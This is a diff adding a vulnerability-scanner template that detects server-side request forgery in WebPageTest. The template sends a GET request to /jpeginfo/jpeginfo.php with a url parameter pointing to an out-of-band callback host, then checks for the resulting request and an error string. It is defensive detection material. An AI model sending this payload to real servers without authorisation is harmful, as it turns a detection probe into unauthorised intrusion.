@@ -1,0 +1,31 @@
+id: webpagetest-ssrf
+name: Web Page Test - Server Side Request Forgery (SSRF)
+author: pdteam
+severity: high
+description: Web Page Test is vulnerable to SSRF.
+tags:
+- ssrf
+- webpagetest
+- oast
+- vuln
+- nuclei
+references:
+- https://thinkloveshare.com/hacking/preauth_remote_code_execution_web_page_test/
+- https://github.com/WPO-Foundation/webpagetest
+info:
+  cwe-id: CWE-918
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /jpeginfo/jpeginfo.php?url={{interactsh-url}}
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - File is not a JPEG Image
+  - type: word
+    part: interactsh_protocol
+    words:
+    - http
